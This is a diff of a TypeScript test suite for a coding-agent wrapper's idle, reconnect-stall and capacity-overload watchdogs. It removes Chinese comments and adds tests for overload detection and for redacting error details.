     await handle.send({ type: 'user', content: 'queued normal message' }, { planMode: false });
     const [, normalParams] = turnStartCalls(host)[1] as [string, Record<string, unknown>];
@@ -31486,14 +32676,12 @@ describe('CodexAgent plan mode', () => {
     const handlers = host.getThreadHandlers();
     if (!handlers) throw new Error('expected thread handlers');
 
-    // 武装后开始一个普通 turn(快照 false), 流式中插话。
     await handle.setPlanMode?.(true);
     await handle.send({ type: 'user', content: 'normal work' }, { planMode: false });
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } });
 
     await handle.steer({ type: 'user', content: '插一句' });
 
-    // 同轮注入:不另起 turn(turn/start 只有最初那一次), 武装态保留给下一个真正的新 turn。
     expect(turnStartCalls(host)).toHaveLength(1);
     expect(host.request.mock.calls.some(([method]) => method === Method.TurnSteer)).toBe(true);
     expect(handle.getPlanMode?.()).toBe(true);
@@ -31521,10 +32709,6 @@ describe('CodexAgent plan mode', () => {
   });
 });
 
-// ── upstream-response-idle watchdog ──────────────────────────────────────────
-// codex 此前只有 willRetry 风暴的终局升级(retry-escalation),覆盖不到 daemon **静默**
-// 卡死(后端连接半开 / 内部死锁 / app-server 不再投递任何通知)—— turn 会永远转圈。
-// 计时语义与 claude-code 侧一致:只在"球在上游"期间走表,工具执行期间停表。
 describe('CodexAgent upstream-response-idle watchdog', () => {
   const IDLE_MS = 60_000;
 
@@ -31812,7 +32996,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       interrupt.reject(new Error('interrupt rejected'));
       await expect(stop).rejects.toThrow('interrupt rejected');
 
-      // 旧快照只剩 10s；新 provider 活动应建立完整 60s deadline。
       await vi.advanceTimersByTimeAsync(10_001);
       expect(interruptAttempts).toBe(1);
       expect(seen).not.toContainEqual(expect.objectContaining({
@@ -31887,7 +33070,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
         item: { id: 'item-1', type: 'commandExecution', command: 'make build' },
       } as never);
 
-      // 球回到上游,再静默满一个阈值 → 该触发
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
 
       expect(
@@ -31903,7 +33085,7 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
     }
   });
 
-  it('迟到的旧 turn collab 收口不重启新 turn idle 计时或注入前台状态', async () => {
+  it.each([false, true])('迟到的旧 turn collab 收口不重启新 turn idle 计时或注入前台状态 omitted=%s', async (omitted) => {
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -31938,7 +33120,11 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       await vi.advanceTimersByTimeAsync(IDLE_MS / 2);
 
       const beforeLate = seen.length;
-      handlers.itemCompleted?.({
+      if (omitted) handlers.itemOmitted?.({
+        threadId: 'start-thread-id', turnId: 'turn-1', phase: 'completed',
+        item: { type: 'collabAgentToolCall', id: 'old-spawn', status: 'completed' },
+      });
+      else handlers.itemCompleted?.({
         threadId: 'start-thread-id',
         turnId: 'turn-1',
         item: {
@@ -31963,9 +33149,9 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
         type: 'status',
         data: expect.objectContaining({ status: 'Generating...' }),
       }));
+      expect(lateEvents.filter(event => event.type === 'agent_task_update').at(-1)?.data)
+        .toMatchObject({ taskId: 'old-spawn', status: omitted ? 'running' : 'completed' });
 
-      // 新 turn 从启动起静默满原始额度就必须收口；旧 turn 的 completed
-      // 不能把已经消耗的一半 idle 配额重置成完整一轮。
       await vi.advanceTimersByTimeAsync(IDLE_MS / 2 + 1);
       expect(seen).toContainEqual(expect.objectContaining({
         type: 'error',
@@ -31978,16 +33164,12 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('interrupt 两次都超时也要收干净本地 turn 状态,会话保持可发(review 第二轮)', async () => {
-    // app-server 彻底哑火时 interruptTurnForPermissionTighten 会两次 ack 超时后放弃,
-    // 而它按设计不动 isTurnInFlight —— 若 watchdog 只依赖它,会话 isTurnRunning() 恒 true,
-    // 之后每条 send 都被 in-flight guard 拒掉,watchdog 报告"已恢复"实际彻底不可用。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
       let turnSeq = 0;
       const host = installFakeHost(agent, (method) => {
         if (method === Method.TurnStart) return { turn: { id: `turn-${++turnSeq}` } };
-        // interrupt 永不响应 → 触发两次 ack 超时
         if (method === Method.TurnInterrupt) return new Promise(() => {}) as never;
         return undefined;
       });
@@ -32001,7 +33183,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
 
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
 
-      // 终态 error 照常推出
       expect(
         seen.some(
           (ev) =>
@@ -32009,7 +33190,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
             (ev.data as { reason?: string } | null)?.reason === 'upstream_response_idle_timeout',
         ),
       ).toBe(true);
-      // 自动续跑可能已经排期：ACK 前必须保持 busy，避免新 turn 撞上旧 transport。
       expect(handle.isTurnRunning?.()).toBe(true);
       await vi.advanceTimersByTimeAsync(10_000 * 2 + 10);
       expect(handle.isTurnRunning?.()).toBe(false);
@@ -32060,17 +33240,12 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('interrupt 始终不 ack → 作废 host(否则坏 daemon 会被下一条 send 复用)', async () => {
-    // watchdog 先推终态 error 但延后本地收口,直到两次 interrupt ACK 都超时才 close /
-    // 退役 host。ACK 前保持 isTurnRunning()=true,自动续跑不会撞上还在 interrupt 的
-    // 旧 transport;ACK 失败后 close 让上层重建,避免把已经哑火整个阈值周期的
-    // app-server 留给下一条 send(review #944 第五轮 P1)。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
       let turnSeq = 0;
       const host = installFakeHost(agent, (method) => {
         if (method === Method.TurnStart) return { turn: { id: `turn-${++turnSeq}` } };
-        // app-server 彻底哑火:中断请求永不返回,两次 ack 都会超时
         if (method === Method.TurnInterrupt) return new Promise<never>(() => {});
         return undefined;
       });
@@ -32086,12 +33261,9 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
-      // 中断结果还没出来(两次 ack 各 10s)—— 此时不许提前作废 host
       expect(eventsEnded).toBe(false);
 
       await vi.advanceTimersByTimeAsync(10_000 * 2 + 10);
-      // close() → eventQueue.end() → 上层 for-await 自然收尾,Session 据此
-      // setStatus('closed'),下一条 send 走 Maker 的 lazy create 重建 handle。
       expect(eventsEnded).toBe(true);
     } finally {
       vi.useRealTimers();
@@ -32099,9 +33271,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('interrupt 始终不 ack → 连共享 app-server host 一起退役', async () => {
-    // handle.close() 只放掉本 thread 的订阅并结束自己的事件队列,共享的 AppServerHost 仍
-    // 留在缓存里 —— 下一次 lazy create 会连回同一个已确诊无响应的 app-server,立刻再卡
-    // 一遍,等于没恢复(review #944 第八轮 P1)。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -32127,9 +33296,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
       await vi.advanceTimersByTimeAsync(IDLE_MS + 10_000 * 2 + 10);
-      // 两次 ack 都超时 → 必须把 host 缓存条目退役,下一个会话才会重建一个新的 app-server。
-      // failIfActive:false —— 别的会话可能还挂在这个 host 上,退役要广播强制退役的终态
-      // transport error 让它们各自收口,而不是抛错放着不管。
       expect(retireHostKey).toHaveBeenCalledTimes(1);
       expect(retireHostKey.mock.calls[0]?.[2]).toMatchObject({ failIfActive: false });
     } finally {
@@ -32138,9 +33304,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('等 interrupt 期间用户起了新 turn → 不关 handle、不退役 host', async () => {
-    // 合成收口把 isTurnInFlight 清成 false,所以两次 ack 的 20s 里新 send 不会被拒。
-    // 无条件 close 会掐死这条健康的新 turn,紧随的 host 退役还会连带终止同 host 上的
-    // 其它会话(review #944 第十七轮 P1)。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -32167,15 +33330,12 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       if (!handlers) throw new Error('expected thread handlers');
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-      // 看门狗开火 → 合成本地收口(isTurnInFlight 清空),interrupt 挂住
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
-      // 用户在两次 ack 的窗口里起了新 turn
       await handle.send({ type: 'user', content: 'next' });
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-2' } } as never);
 
       await vi.advanceTimersByTimeAsync(10_000 * 2 + 10);
 
-      // 新 turn 必须活着:既不关 handle,也不退役 host
       expect(eventsEnded).toBe(false);
       expect(retireHostKey).not.toHaveBeenCalled();
       await handle.close();
@@ -32185,11 +33345,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('等 interrupt 期间新 turn 起了又正常结束 → 依然不关 handle、不退役 host', async () => {
-    // 上一个用例里新 turn 在窗口结束时**仍在跑**,所以看瞬时的 isTurnInFlight /
-    // currentTurnId 就够。但新 turn 完全可能在这 20s 里跑完:handleTurnCompleted 把两个
-    // 瞬时量双双复位,只看它们就会误判成"没人用了",照样关掉一个刚刚证明自己健康的 host,
-    // 并连带退役同 host 上的其它会话(review #944 第十八轮 P1)。判据必须是单调的
-    // turnStartGeneration:它答得了"期间有没有发生过新活儿"。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -32216,16 +33371,14 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       if (!handlers) throw new Error('expected thread handlers');
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-      // 看门狗开火 → 合成本地收口,interrupt 挂住
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
-      // 窗口里起了新 turn,并且**在窗口内就正常结束**
       await handle.send({ type: 'user', content: 'next' });
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-2' } } as never);
       handlers.turnCompleted?.({
         threadId: 'start-thread-id',
         turn: { id: 'turn-2', status: 'completed' },
       });
-      expect(handle.isTurnRunning?.()).toBe(false); // 瞬时量已被复位,只看它就会误判
+      expect(handle.isTurnRunning?.()).toBe(false);
 
       await vi.advanceTimersByTimeAsync(10_000 * 2 + 10);
 
@@ -32238,9 +33391,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('等 interrupt 期间 host 已被换掉 → 不退役那个新的健康 host', async () => {
-    // 两次 interrupt ack 要等 20s,期间别的路径(auth / 凭证重启)完全可能已经把这个 key
-    // 下的 host 换成新实例。retireHostKey 只按 key 查删,不加身份闸就会把新 host 退役、
-    // 连带终止它名下正在干活的会话(review #944 第九轮 P1)。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -32265,8 +33415,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       if (!handlers) throw new Error('expected thread handlers');
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-      // 看门狗开火,但在两次 ack 超时之前,别的路径(auth / 凭证重启)已经在这个 key 下
-      // 放了一个**新的** host —— isCurrentHost 由此判假。
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
       (agent as unknown as { hosts: Map<string, unknown> }).hosts.set('local', {
         replacement: true,
@@ -32283,7 +33431,7 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
-      const host = installIdleHost(agent); // TurnInterrupt 正常返回 {}
+      const host = installIdleHost(agent);
       const handle = await startIdleSession(agent, 'session-idle-interrupt-ok');
       let eventsEnded = false;
       void (async () => {
@@ -32304,8 +33452,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
   });
 
   it('系统挂起期间不计额度,醒来不立刻开火', async () => {
-    // 与 Session 层同源的问题:一个 30 分钟的长定时器在唤醒后到期就立刻开火,一次午休
-    // 足以中断一条完全健康的 turn(review #944 第十二轮 P1)。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -32317,7 +33463,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
       if (!handlers) throw new Error('expected thread handlers');
       handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-      // 合盖睡 8 小时:壁钟前进,但定时器没有按比例推进
       vi.setSystemTime(Date.now() + 8 * 3_600_000);
       await vi.advanceTimersByTimeAsync(IDLE_MS);
       expect(
@@ -32328,7 +33473,6 @@ describe('CodexAgent upstream-response-idle watchdog', () => {
         ),
       ).toBe(false);
 
-      // 吸收不等于豁免:醒来后继续静默满一个阈值,照常开火
       await vi.advanceTimersByTimeAsync(IDLE_MS + 1);
       expect(
         seen.some(
@@ -32379,8 +33523,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
   const RECONNECT_STALL_MS = 120_000;
 
   beforeEach(() => {
-    // 本组只验证显式 `Reconnecting... N/M` deadline，不让 30min upstream-idle
-    // 看门狗参与计时与收口。
     vi.stubEnv('XDT_CODEX_IDLE_TIMEOUT_MS', '0');
   });
 
@@ -32519,8 +33661,287 @@ describe('CodexAgent reconnect-stall watchdog', () => {
     }
   });
 
-  // #7055: after WebSocket retries Codex uploads the full history over HTTPS and emits
-  // nothing until the upload ends; on a slow link that exceeds the reconnect deadline.
+  it('surfaces upstream-overload early on proxy capacity push even when Codex suppresses retry 1/5', async () => {
+    vi.useFakeTimers();
+    try {
+      let pushCapacity: ((event: { threadId: string; signal: { code: 'server_is_overloaded'; status?: number; retryAfterMs?: number; observedAt: number } }) => void) | null = null;
+      const agent = new CodexAgent({
+        ...createDeps(),
+        subscribeCodexUpstreamCapacity: (_sessionId, listener) => {
+          pushCapacity = listener;
+          return () => { pushCapacity = null; };
+        },
+      });
+      const { host, handle, seen } = await startReconnectTurn(
+        agent,
+        'session-capacity-silent-retry-1',
+      );
+      expect(pushCapacity).not.toBeNull();
+      pushCapacity!({
+        threadId: 'start-thread-id',
+        signal: { code: 'server_is_overloaded', status: 503, observedAt: Date.now() },
+      });
+      await vi.advanceTimersByTimeAsync(0);
+
+      expect(seen).toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({
+          reason: 'upstream-overload',
+          codexErrorInfo: 'serverOverloaded',
+          errorStatus: 503,
+          isTerminal: false,
+          willRetry: true,
+        }),
+      }));
+
+      await vi.advanceTimersByTimeAsync(30_001);
+      expect(seen).toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({
+          reason: 'upstream-overload',
+          codexErrorInfo: 'serverOverloaded',
+          errorStatus: 503,
+          isTerminal: true,
+          willRetry: false,
+          message: 'Selected model is at capacity. Please try a different model.',
+        }),
+      }));
+      expect(seen).not.toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({ reason: 'codex_reconnect_stalled' }),
+      }));
+      expect(handle.isTurnRunning?.()).toBe(false);
+      expect(host.request.mock.calls).toContainEqual([
+        Method.TurnInterrupt,
+        expect.objectContaining({ turnId: 'turn-1' }),
+      ]);
+      await handle.close();
+      expect(pushCapacity).toBeNull();
+    } finally {
+      vi.useRealTimers();
+    }
+  });
+
+  it('fails fast into upstream-overload when proxy observes explicit retryAfterMs exceeding 120s', async () => {
+    vi.useFakeTimers();
+    try {
+      let pushCapacity: ((event: { threadId: string; signal: { code: 'server_is_overloaded'; status?: number; retryAfterMs?: number; observedAt: number } }) => void) | null = null;
+      const agent = new CodexAgent({
+        ...createDeps(),
+        subscribeCodexUpstreamCapacity: (_sessionId, listener) => {
+          pushCapacity = listener;
+          return () => { pushCapacity = null; };
+        },
+      });
+      const { handle, seen } = await startReconnectTurn(
+        agent,
+        'session-capacity-long-retry-after',
+      );
+      pushCapacity!({
+        threadId: 'start-thread-id',
+        signal: { code: 'server_is_overloaded', status: 503, retryAfterMs: 368_000, observedAt: Date.now() },
+      });
+
+      await vi.advanceTimersByTimeAsync(1_501);
+      expect(seen).toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({
+          reason: 'upstream-overload',
+          codexErrorInfo: 'serverOverloaded',
+          errorStatus: 503,
+          isTerminal: true,
+        }),
+      }));
+      expect(handle.isTurnRunning?.()).toBe(false);
+      await handle.close();
+    } finally {
+      vi.useRealTimers();
+    }
+  });
+
+  it('arms 30s capacity stall watchdog on willRetry serverOverloaded notification without Reconnecting text', async () => {
+    vi.useFakeTimers();
+    try {
+      const agent = new CodexAgent(createDeps());
+      const { handle, handlers, seen } = await startReconnectTurn(
+        agent,
+        'session-capacity-will-retry-notification',
+      );
+      handlers.error?.({
+        threadId: 'start-thread-id',
+        turnId: 'turn-1',
+        willRetry: true,
+        error: {
+          message: 'Selected model is at capacity. Please try a different model.',
+          codexErrorInfo: 'serverOverloaded',
+        },
+      });
+
+      await vi.advanceTimersByTimeAsync(30_001);
+      expect(seen).toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({
+          reason: 'upstream-overload',
+          codexErrorInfo: 'serverOverloaded',
+          isTerminal: true,
+        }),
+      }));
+      expect(seen).not.toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({ reason: 'codex_reconnect_stalled' }),
+      }));
+      expect(handle.isTurnRunning?.()).toBe(false);
+      await handle.close();
+    } finally {
+      vi.useRealTimers();
+    }
+  });
+
+  it('maps bare Reconnecting... 2/5 to upstream-overload via proxy pull fallback and clears on recovery', async () => {
+    vi.useFakeTimers();
+    try {
+      let observed: { code: 'server_is_overloaded'; status?: number; observedAt: number } | undefined;
+      const agent = new CodexAgent({
+        ...createDeps(),
+        getObservedCodexUpstreamCapacity: () => observed,
+      });
+      const { handle, handlers, seen } = await startReconnectTurn(
+        agent,
+        'session-capacity-pull-fallback',
+      );
+      observed = { code: 'server_is_overloaded', status: 503, observedAt: Date.now() };
+      emitReconnect(handlers, 2);
+
+      await vi.advanceTimersByTimeAsync(10_000);
+      handlers.agentMessageDelta?.({ threadId: 'start-thread-id', turnId: 'turn-1', itemId: 'm1', delta: 'Recovered' });
+      observed = undefined;
+      await vi.advanceTimersByTimeAsync(30_000);
+      expect(seen).not.toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({ isTerminal: true }),
+      }));
+
+      observed = { code: 'server_is_overloaded', status: 503, observedAt: Date.now() };
+      emitReconnect(handlers, 2);
+      await vi.advanceTimersByTimeAsync(30_001);
+      expect(seen).toContainEqual(expect.objectContaining({
+        type: 'error',
+        data: expect.objectContaining({
+          reason: 'upstream-overload',
+          codexErrorInfo: 'serverOverloaded',
+          isTerminal: true,
+        }),
+      }));
+      await handle.close();
+    } finally {
+      vi.useRealTimers();
+    }
+  });
+
+  it('retains the pending tool count and latest safe upstream status through watchdog settlement and clears them for the next turn', async () => {
+    vi.useFakeTimers();
+    try {
+      const { handle, handlers, seen } = await startReconnectTurn(new CodexAgent(createDeps()), 'gateway-diagnostics');
+      const reconnect = (turnId: string, attempt: number, status?: number) => handlers.error?.({
+        threadId: 'start-thread-id', turnId, willRetry: true,
+        error: { message: `Reconnecting... ${attempt}/5`,
+          ...(status ? { codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: status } } } : {}),
+          additionalDetails: 'https://private.invalid/?token=secret PRIVATE_RESPONSE EOF',
+        },
+      } as never);
+      handlers.itemStarted?.({ threadId: 'start-thread-id', turnId: 'turn-1',
+        item: { type: 'commandExecution', id: 'cmd-pending', command: 'build', status: 'inProgress' },
+      } as never);
+      reconnect('turn-1', 1, 502);
+      await vi.advanceTimersByTimeAsync(60_000);
+      reconnect('turn-1', 2, 503);
+      reconnect('turn-1', 3);
+      await vi.advanceTimersByTimeAsync(60_001);
+      expect(seen).toContainEqual(expect.objectContaining({ type: 'error', data: expect.objectContaining({
+        reason: 'codex_reconnect_stalled', errorStatus: 503, isTerminal: true,
+        reconnectAttempt: 3, reconnectMaxAttempts: 5, pendingToolCount: 1,
+        message: expect.stringContaining('Last reconnect attempt: 3/5. Pending tool calls at interruption: 1.'), idleMs: 120_000,
+      }) }));
+      expect(seen).toContainEqual(expect.objectContaining({ type: 'error', data: expect.objectContaining({
+        message: expect.stringMatching(/unconfirmed tool results.*\(HTTP 503\)/),
+      }) }));
+      expect(JSON.stringify(seen)).not.toMatch(/private|secret|PRIVATE_RESPONSE|EOF/);
+      const priorEnd = seen.length;
+      await handle.send({ type: 'user', content: 'next' });
+      handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-2' } } as never);
+      reconnect('turn-1', 4, 504);
+      reconnect('turn-2', 1);
+      await vi.advanceTimersByTimeAsync(RECONNECT_STALL_MS + 1);
+      const terminal = seen.slice(priorEnd).find(e => e.type === 'error' && (e.data as { reason?: string }).reason === 'codex_reconnect_stalled');
+      expect(terminal).toBeDefined();
+      expect(terminal!.data).not.toHaveProperty('errorStatus');
+      expect(terminal!.data).toMatchObject({ reconnectAttempt: 1, reconnectMaxAttempts: 5, pendingToolCount: 0 });
+      expect((terminal!.data as { message: string }).message).not.toContain('HTTP');
+      await handle.close();
+    } finally { vi.useRealTimers(); }
+  });
+
+  it.each([false, true])('clears gateway diagnosis on real progress (late success: %s)', async lateSuccess => {
+    vi.useFakeTimers();
+    try {
+      const ack = deferred<unknown>();
+      const { handle, handlers, seen } = await startReconnectTurn(new CodexAgent(createDeps()), 'gateway-recovery', ack.promise);
+      handlers.error?.({ threadId: 'start-thread-id', turnId: 'turn-1', willRetry: true,
+        error: { message: 'Reconnecting... 1/5', codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: 502 } } },
+      } as never);
+      handlers.agentMessageDelta?.({ threadId: 'start-thread-id', turnId: 'turn-1', itemId: 'answer', delta: 'Recovered' });
+      handlers.itemCompleted?.({ threadId: 'start-thread-id', turnId: 'turn-1',
+        item: { type: 'agentMessage', id: 'answer', text: 'Recovered', phase: 'final_answer' },
+      } as never);
+      emitReconnect(handlers, 1);
+      await vi.advanceTimersByTimeAsync(RECONNECT_STALL_MS + 1);
+      if (lateSuccess) handlers.turnCompleted?.({ threadId: 'start-thread-id', turn: {
+        id: 'turn-1', status: 'completed', items: [{ type: 'agentMessage', id: 'final', text: 'Recovered', phase: 'final_answer' }],
+      } } as never);
+      ack.resolve({});
+      await vi.advanceTimersByTimeAsync(1);
+      const terminals = seen.filter(e => e.type === 'error' && (e.data as { isTerminal?: boolean }).isTerminal);
+      if (lateSuccess) {
+        expect(terminals).toEqual([]);
+        expect(seen).toContainEqual(expect.objectContaining({ type: 'done', data: expect.objectContaining({ result: 'Recovered' }) }));
+      } else {
+        expect(terminals).toHaveLength(1);
+        expect(terminals[0]!.data).not.toHaveProperty('errorStatus');
+      }
+      await handle.close();
+    } finally { vi.useRealTimers(); }
+  });
+
+  it.each([
+    { before: undefined, during: 502, expected: 502 },
+    { before: 502, during: 503, expected: 503 },
+    { before: 502, during: undefined, expected: undefined },
+    { before: 502, during: null, expected: 502 },
+  ])('preserves current reconnect facts when Stop fails: %j', async scenario => {
+    vi.useFakeTimers();
+    try {
+      const ack = deferred<unknown>();
+      const { host, handle, handlers, seen } = await startReconnectTurn(new CodexAgent(createDeps()), 'stop-diagnostics', ack.promise);
+      const reconnect = (status?: number) => handlers.error?.({
+        threadId: 'start-thread-id', turnId: 'turn-1', willRetry: true,
+        error: { message: 'Reconnecting... 1/5',
+          ...(status === undefined ? {} : { codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: status } } }),
+        },
+      } as never);
+      reconnect(scenario.before);
+      const stopping = expect(handle.requestGracefulStop?.()).rejects.toThrow('interrupt rejected');
+      if (scenario.during !== null) reconnect(scenario.during);
+      ack.reject(new Error('interrupt rejected'));
+      await stopping;
+      host.request.mockImplementation(async method => method === Method.TurnInterrupt ? {} : undefined);
+      await vi.advanceTimersByTimeAsync(RECONNECT_STALL_MS + 1);
+      const terminal = seen.find(e => e.type === 'error' && (e.data as { reason?: string }).reason === 'codex_reconnect_stalled');
+      expect(terminal).toBeDefined();
+      expect((terminal!.data as { errorStatus?: number }).errorStatus).toBe(scenario.expected);
+      await handle.close();
+    } finally { vi.useRealTimers(); }
+  });
+
   it('HTTPS 回退开始后不再按重连 deadline 中断正在上传的请求', async () => {
     vi.useFakeTimers();
     try {
@@ -32563,7 +33984,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
       findRolloutPath: (id: string) => Promise<string>;
       hasLocalCodexHome: () => boolean;
     };
-    // Cold resume has a session history home but must not populate the global account cache.
     const localHome = vi.spyOn(proto, 'hasLocalCodexHome').mockReturnValue(false);
     const find = vi.spyOn(proto, 'findRolloutPath').mockResolvedValue('/tmp/mock-oversized.jsonl');
     const measure = vi.spyOn(await import('./rollout-sanitize.js'), 'measureRolloutLiveTailStats')
@@ -32838,10 +34258,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
 
 
   it('子代理进展不算主 turn 恢复:reconnect deadline 照旧到点收口', async () => {
-    // eventQueue.push 的探针会刷新 upstreamIdleLastEventAt + armUpstreamIdle(),并把事件喂给
-    // observeReconnectStallEvent —— 而 `agent_task_update` 就在 isReconnectRecoveryEvent 的
-    // 白名单里(那对 Claude 主线程的 Task 更新是对的)。于是子线程一有进展就清掉 reconnect
-    // deadline:主 turn 其实已经哑火,却因为子代理还在跑而永远检测不出来(review)。
     vi.useFakeTimers();
     try {
       const agent = new CodexAgent(createDeps());
@@ -32849,9 +34265,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
         agent,
         'session-reconnect-descendant',
       );
-      // spawn 登记必须发生在 reconnect 提示**之前**:itemStarted 是主线程事件,它本身就是
-      // 合法的主 turn 进展、会清掉 deadline(第一版测试把它放在后面,于是测的是"主线程事件
-      // 清了 deadline",而不是"子代理帧不该清")。
       handlers.descendantThreadStarted?.({
         thread: { id: 'child-1', parentThreadId: 'start-thread-id' },
       } as never);
@@ -32863,7 +34276,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
 
       emitReconnect(handlers, 1);
 
-      // 此后主线程一条事件都不发,只有子代理持续产出进展(每 30s 一次工具调用)。
       for (let i = 0; i < 4; i += 1) {
         await vi.advanceTimersByTimeAsync(30_000);
         handlers.descendantNotification?.('child-1', 'item/started', {
@@ -32873,9 +34285,7 @@ describe('CodexAgent reconnect-stall watchdog', () => {
         });
       }
 
-      // 卡片确实在更新(证明子代理帧真的流过来了,不是测试没生效)。
       expect(seen.filter((e) => e.type === 'agent_task_update').length).toBeGreaterThan(0);
-      // 关键:deadline 不被子代理帧续命,照旧到点收口。
       await vi.advanceTimersByTimeAsync(RECONNECT_STALL_MS + 1);
       expect(seen).toContainEqual(expect.objectContaining({
         type: 'error',
@@ -33084,8 +34494,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
       }));
       expect(handle.isTurnRunning?.()).toBe(true);
 
-      // Codex may report the old turn's terminal notification before the
-      // interrupt RPC response. It must not release the admission guard.
       handlers.turnCompleted?.({
         threadId: 'start-thread-id',
         turn: { id: 'turn-1', status: 'failed' },
@@ -33388,8 +34796,6 @@ describe('CodexAgent reconnect-stall watchdog', () => {
       } as never);
 
       await vi.advanceTimersByTimeAsync(RECONNECT_STALL_MS + 1);
-      // handle.close() 立即释放本 thread；共享 host 只有在两次 interrupt ack 都超时后
-      // 才允许退役。
       expect(handle.isTurnRunning?.()).toBe(false);
       expect(retireHostKey).not.toHaveBeenCalled();
       await vi.advanceTimersByTimeAsync(10_000 * 2 + 10);
@@ -33408,26 +34814,19 @@ describe('CodexAgent reconnect-stall watchdog', () => {
 });
 
 describe('CodexAgent context window reporting', () => {
-  // agent 侧只负责两件事:按 turn 归属模型、已核实上限存在时优先用它(2026-08-04 起
-  // 不再与上报值取小,见 capContextWindow 注释)。
-  // 「目录里这个窗口算不算已核实、该用哪条路由的」判定在 host
-  // (apps/desktop/.../catalog-to-descriptors.ts 的 resolveVerifiedContextWindow,有独立用例)。
   const GATEWAY_MODEL = 'codex/gpt-5.6-sol';
   const WIDE_MODEL = 'codex/gpt-wide';
 
-  /** 注入 host 侧解析器;返回 null = 该路由没有已核实上限(不收敛)。 */
   function agentWithVerified(resolve: (providerId: string | null | undefined, modelId: string) => number | null) {
     return new CodexAgent(
       createDeps({}, { resolveVerifiedContextWindow: resolve } as never),
     );
   }
 
-  /** 最常见形态:按 model id 给固定的已核实上限。 */
   function agentWithWindows(windows: Record<string, number>) {
     return agentWithVerified((_providerId, modelId) => windows[modelId] ?? null);
   }
 
-  /** turn/start 与 settings/update 都要能应答: setModel 会推 thread/settings/update。 */
   function installTurnCapableHost(agent: CodexAgent) {
     let turnSeq = 0;
     return installFakeHost(agent, (method) => {
@@ -33492,7 +34891,6 @@ describe('CodexAgent context window reporting', () => {
     });
     const handle = await agent.startSession({ sessionId: 'resumed-window-generation', model: GATEWAY_MODEL, workingDir: '/repo' });
     const handlers = host.getThreadHandlers()!;
-    // A real app-server cold resume can replay the previous run's 32K usage.
     pushUsage(handlers, '', 30_400);
     await handle.send({ type: 'user', content: 'Continue with the expanded context.' });
     await handle.getCodexContextWindowInfo?.();
@@ -33588,7 +34986,6 @@ describe('CodexAgent context window reporting', () => {
 
     if (!handle.setModel) throw new Error('expected setModel support');
     await handle.setModel('claude-opus-5');
-    // 目录切换不代表 native 已扩大窗口; 容量仍以新 turn 的实际报告为准。
     await handle.send({ type: 'user', content: 'again' });
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-2' } } as never);
     pushUsage(handlers, 'turn-2', 258_400);
